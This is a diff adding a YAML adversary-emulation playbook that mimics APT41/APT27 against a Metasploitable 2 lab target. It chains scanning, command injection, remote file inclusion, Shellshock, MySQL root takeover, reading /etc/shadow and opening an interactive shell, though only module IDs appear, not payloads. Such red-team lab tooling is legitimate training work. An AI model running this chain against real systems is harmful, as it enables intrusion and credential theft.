@@ -1,0 +1,88 @@
+name: apt_ms2_panda
+version: 2
+description: 'Wicked Panda (APT41, alias Double Dragon / Emissary Panda APT27)
+  emulation on the Metasploitable 2 Linux gym: web-application foothold sweep,
+  Unix shell execution, database credential access, shadow collection and
+  sync surfaces.'
+enabled: true
+tags:
+- apt
+- panda
+- apt41
+- apt27
+- metasploitable2
+- linux
+- gym
+platforms:
+- linux
+defaults:
+  lhost: 127.0.0.1
+  lport: '4444'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the gym target.
+  run: assign target {target}
+- id: scan
+  phase: recon
+  description: Scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: web_cmd_injection
+  phase: initial_access
+  description: DVWA command injection foothold (T1059.004 over T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_dvwa_command_injection
+    --rhost {target} --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 180
+  continue_on_error: true
+- id: web_rfi
+  phase: initial_access
+  description: Mutillidae remote file inclusion foothold (T1190).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_mutillidae_rfi --rhost
+    {target} --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 180
+  continue_on_error: true
+- id: shellshock
+  phase: initial_access
+  description: Shellshock CGI exploitation (T1190 to T1059.004).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_shellshock --rhost {target}
+    --lhost {lhost} --lport {lport} --port 80 --feed
+  timeout: 180
+  continue_on_error: true
+- id: mysql_root
+  phase: credential_access
+  description: MySQL root takeover for database credential access (T1078).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_mysql_root --rhost {target}
+    --lhost {lhost} --lport {lport} --port 3306 --feed
+  timeout: 180
+  continue_on_error: true
+- id: shadow_read
+  phase: credential_access
+  description: Read /etc/shadow through the database (T1003.008).
+  run: python3 modules/atomic_exploit_bridge.py run --id ms2_mysql_file_read --rhost
+    {target} --lhost {lhost} --lport {lport} --port 3306 --feed
+  timeout: 180
+  continue_on_error: true
+- id: sweep
+  phase: execution
+  description: Full YAML exploit sweep from scan triggers.
+  run: atomic_exploit
+  timeout: 600
+  continue_on_error: true
+- id: shell
+  phase: postexp
+  description: Open the interactive shell through the exec-capable foothold.
+  run: atomic_shell --interactive {target}
+  timeout: 120
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
